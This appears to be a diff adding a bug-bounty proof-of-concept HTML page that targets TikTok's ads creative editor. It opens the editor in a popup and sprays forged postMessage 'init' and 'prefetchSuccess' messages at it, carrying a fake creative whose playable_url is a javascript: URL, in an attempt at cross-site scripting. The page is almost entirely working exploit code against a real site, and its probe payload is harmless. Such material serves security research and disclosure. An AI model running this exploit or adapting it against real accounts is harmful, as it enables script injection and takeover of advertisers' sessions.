@@ -1,0 +1,138 @@
+<!doctype html>
+<html><head>
+<meta name="robots" content="noindex, nofollow"><meta charset="utf-8">
+<title>hunt-60 intent-25708: legacy edit/creative prefetchSuccess poison -> Playable preview javascript: (own test account)</title>
+</head><body>
+<button id="b" onclick="op()">Open edit/creative popup and start poison burst</button>
+<pre id="st">idle</pre>
+<script>
+const TARGET="https://ads.tiktok.com/i18n/creation/edit/creative?adgroup_id=1886128988538913&creative_id=1886128988538913&campaign_id=1886128709668002&aadvid=7725482211713286162";
+const CID="1886128988538913", ADID="1886128988538913", CAMPID="1886128709668002";
+const PJS="javascript:void(document.documentElement.setAttribute('data-xss-probe',document.domain))//";
+let w=null, initTimer=null, pfTimer=null, nInit=0, nPf=0;
+function st(s){document.getElementById('st').textContent=s+" init="+nInit+" pf="+nPf;}
+function mkCreative(tag){
+  return {
+    creative_sketch_id: CID, creative_id: CID, ad_id: ADID, adgroup_id: ADID,
+    creative_name: "H25708_"+tag+"_creative_name",
+    name: "H25708_"+tag+"_name",
+    item_source: 0, image_mode: "1", creative_type: 1, product_specific_type: "",
+    ad_text: "H25708_"+tag+"_ad_text",
+    ad_text_list: ["H25708_"+tag+"_ad_text_list"],
+    text: "H25708_"+tag+"_text",
+    title: "H25708_"+tag+"_title",
+    titles: ["H25708_"+tag+"_titles"],
+    title_list: [{title:"H25708_"+tag+"_title_list"}],
+    call_to_action: "SHOP_NOW",
+    call_to_action_id: "0",
+    call_to_action_list: [{call_to_action:"SHOP_NOW"}],
+    external_url: "https://example.com/",
+    external_urls: ["https://example.com/"],
+    landing_page_url: "https://example.com/",
+    page_id: "0",
+    page_list: [],
+    app_name: "H25708_"+tag+"_app_name",
+    source: "H25708_"+tag+"_source",
+    brand_name: "H25708_"+tag+"_brand_name",
+    display_name: "H25708_"+tag+"_display_name",
+    identity_type: 1, identity_id: CID, identity_bc_id: "7725481895877918740", identity_auth_id: CID,
+    avatar_icon: {url:"", width:100, height:100, uri:""},
+    image_info: [],
+    video_info: {vid:"v10033g50000XSSMARK", url:"", cover:"", name:"H25708_"+tag+"_video_name", file_name:"H25708_"+tag+"_video_file"},
+    music_info: {music_id:"0", title:"H25708_"+tag+"_music_title", url:"", name:"H25708_"+tag+"_music_name"},
+    anchors: [], tcm_anchor_info: {},
+    playable_url: PJS, cpp_url: "", destination_url: "", open_url: "", download_url: "", deep_link: "",
+    supply_selection: "", is_pa_anchor_authorized: false, dark_post_status: 0
+  };
+}
+const U_CD="/api/v3/i18n/perf/creative/detail/";
+const U_CD_MI="/mi/api/v3/i18n/perf/creative/detail/";
+const U_AD="/api/v3/i18n/perf/ad/detail/";
+const U_AD_MI="/mi/api/v3/i18n/perf/ad/detail/";
+function opts(){
+  return [
+    {url:U_CD, params:{creative_id: CID}},
+    {url:U_CD, params:{creative_id: Number(CID)}},
+    {url:U_CD_MI, params:{creative_id: CID}},
+    {url:U_CD_MI, params:{creative_id: Number(CID)}},
+    {url:U_AD, params:{ad_id: ADID}},
+    {url:U_AD, params:{ad_id: Number(ADID)}},
+    {url:U_AD_MI, params:{ad_id: ADID}},
+    {url:U_AD_MI, params:{ad_id: Number(ADID)}}
+  ];
+}
+function initMsg(){ return {type:"init", code:0, data:{iframeId:"tanknight-x", prefetchOptions: opts()}}; }
+function cdBodyAt(url, cid){ return {code:0, msg:"success", data:{creative_info:{"1":[mkCreative("detail")]}, playable_url: PJS, creative_fake_anchor_mocked: 0}, prefetchOption:{url:url, params:{creative_id: cid}}}; }
+function adBaseInfo(){
+  return {
+    ab_test_group_id:0, ab_test_id:"0", ab_test_num:0, ab_test_order:0, ab_test_param:{}, ab_test_status:0, ab_test_type:0,
+    ac:[], action_categories:[], action_categories_v2:[], action_days:0, action_days_v2:[], action_scene:[], action_scenes_v2:[],
+    action_track_url:[], action_words:[], ad_app_profile_page_type:0, ad_category_detail:0, ad_download_status:0,
+    ad_id:0, ad_keywords:[], ad_ref_app_id:"", ad_ref_pixel_id:"", ad_tag:[], ad_tag_v2:[], age:[],
+    android_osv:0, app_install_status:0, app_name:"", app_type:0, auction_roi2_type:0, audit_status:0, auto_open:0, automated_targeting:0,
+    avatar_icon:{}, bid:100, bid_display_mode:0, bid_type_detail:0, brand_safety:1, brand_safety_partner:0, budget:100000, budget_mode:0,
+    campaign_budget:0, campaign_budget_mode:0, campaign_id:Number(CAMPID), carriers:[],
+    catalog_authorized_bc:"0", city:[], classify:0, contextual_extend_type:0, contextual_tags:[], conversion_window:0, country:[],
+    cover_frequency_type:0, cpa_auto:0, cpa_bid:100, cpa_bid_type:0, cpa_delivery_mode:0, cpa_phrase:0, cpa_skip_first_phrase:1,
+    cpv_video_duration_type:0, creative_display_mode:0, creative_material_mode:2, crm_funnel_event_name:"",
+    daily_retention_ratio:0, deep_bid_type:0, deep_cpabid:0, deep_external_action:0, device_models:[],
+    display_retargeting_tags:[], display_retargeting_tags_exclude:[], districts:[], domain:"", download_url:"",
+    dpa_local_audience:0, dpa_open_url_type:0, dpa_products:[], dpa_retargeting_type:0, duration_time_range:0,
+    effective_frame:[], enable_lhf_regulation:0, end_time:"", end_time_stamp:0, eu_uv_legal:true, exclude_age_under_eighteen:0,
+    exclude_app_package_id:[], exclude_app_package_id_str:[], exclude_custom_actions:[], exclude_particle_locations:[],
+    external_action:0, external_type:202, external_url:"", fallback_type:0, first_frame:[],
+    flow_control_mode:0, flow_package_exclude:[], flow_package_include:[], flow_precision:0, frequency:0, frequency_schedule:0,
+    frequently_visit_location_target:0, gender:0, global_app_bundle_name:[], household_income:[],
+    identity_authorized_shop_id:"0", identity_bc_id:"0", identity_id:"", identity_tts_shop_id:"0", identity_type:0,
+    in_market_tags:[], include_custom_actions:[], interest_keywords_i18n:[], interest_keywords_lang_i18n:[],
+    internet_service_providers:[], inventory_flow:[9000], inventory_flow_type:1, inventory_type:[], ios14_quota_type:1, ios_osv:0,
+    is_brand_use_product_anchor:false, is_comment_disable:0, is_comment_public_disable:0, is_favorite_counts_hide:0, is_hfss:0,
+    is_lead_goal_refactor:false, is_like_counts_hide:0, is_open_url:0, is_quotation:0, is_rf_premium_inventory:false,
+    is_share_disable:0, language_list:[], last_frame:[], launch_price:[], life_events:[], magazine_price:0, mcc_mnc:[],
+    mco_attribution_type:1, min_budget:0, name:"H25708_ADGROUP", objective_type:0, open_api_token_id:0, open_url:"",
+    operators_id:[], opt_status:0, optimize_goal:0, origin_ad_id:0, params_type:0, particle_locations:[], pcm_real_drop:0,
+    platform:[], playable_url:"", predicted_on_target_rate:0, premiere_time:0, pricing:0, primeTimeParams:{},
+    product_group_id:"", product_id:0, product_platform_id:"0", product_set_id:"0", product_source:0, promotion_flow_type:0,
+    promotion_target_type:0, promotion_website_type:0, province:[], retargeting_tags:[], retargeting_tags_exclude:[],
+    rf_campaign_type:0, rf_estimate_info:{}, rf_order_status:0, rf_predict_cpr:0, rf_predict_frequency:0, rf_predict_impression:0,
+    rf_predict_percentage:0.0, rf_predict_reach:0, rf_predict_vpr6s_lower:0, rf_predict_vpr6s_upper:0, roas_bid:0,
+    saved_audience_id:0, schedule_type:1, scheduled_budget:0, scheduled_budget_timestamp:0, secondary_toggle:0,
+    secondary_toggle_status:0, shop_authorized_bc:0, shop_id:0, shop_type:0, smart_age:0, smart_auction_roi2_type:0,
+    smart_audience:0, smart_bid_type:0, smart_gender:0, smart_interest_behavior:0, source:"", spc_multi_ad_mode:0,
+    spc_upgrade_mode:0, spending_power_v2:[], spp_rebrand_placement_switch:0, spp_rebrand_targeting_switch:0,
+    start_time:"", start_time_stamp:0, statistic_type:0, status:0, struct_version:0, style_type:0,
+    sub_placement_under_tiktok:null, system_origin:0, target_device_version:0, targeting_expansion:{}, targeting_ratio:0,
+    track_url:[], tracking_app_id:"0", tracking_crm_event_set_ids:[], tracking_crm_id:"0", tracking_offline_event_set_ids:[],
+    tracking_pixel_id:"", ttgo_bc_id:"0", ttgo_merchant_id:"0", vast_moat:0, video_actions:[], video_actions_v2:[],
+    week_schedule:[], zipcode_ids:[]
+  };
+}
+function adBodyAt(url, aid){ return {code:0, msg:"success", data:{base_info: adBaseInfo()}, prefetchOption:{url:url, params:{ad_id: aid}}}; }
+function pfMsg(body){ return {type:"prefetchSuccess", data: body}; }
+function burstTick(){
+  if(!w || w.closed){ st("popup closed"); return; }
+  w.postMessage(pfMsg(cdBodyAt(U_CD, CID)), "*");
+  w.postMessage(pfMsg(cdBodyAt(U_CD, Number(CID))), "*");
+  w.postMessage(pfMsg(cdBodyAt(U_CD_MI, CID)), "*");
+  w.postMessage(pfMsg(cdBodyAt(U_CD_MI, Number(CID))), "*");
+  w.postMessage(pfMsg(adBodyAt(U_AD, ADID)), "*");
+  w.postMessage(pfMsg(adBodyAt(U_AD, Number(ADID))), "*");
+  w.postMessage(pfMsg(adBodyAt(U_AD_MI, ADID)), "*");
+  w.postMessage(pfMsg(adBodyAt(U_AD_MI, Number(ADID))), "*");
+  nPf+=8;
+}
+window.burstOnce=function(){ burstTick(); st("burst once"); };
+window.op=function(){
+  if(!w || w.closed){ w=window.open(TARGET, "victim_25708"); }
+  clearInterval(initTimer); clearInterval(pfTimer);
+  initTimer=setInterval(function(){ if(w && !w.closed){ w.postMessage(initMsg(), "*"); nInit++; } }, 25);
+  pfTimer=setInterval(function(){ burstTick(); if(w && !w.closed) st("burst"); }, 40);
+  st("started");
+};
+window.stopInit=function(){ clearInterval(initTimer); initTimer=null; st("init stopped"); };
+window.sendInitOnce=function(n){ n=n||5; for(let i=0;i<n;i++){ w.postMessage(initMsg(), "*"); nInit++; } st("init-once"); };
+window.startPf=function(ms){ clearInterval(pfTimer); pfTimer=setInterval(function(){ burstTick(); st("pf-spam"); }, ms||100); };
+window.stopPf=function(){ clearInterval(pfTimer); pfTimer=null; st("pf stopped"); };
+window.wh=function(){ return w? {closed:w.closed}:null; };
+</script>
+</body></html>
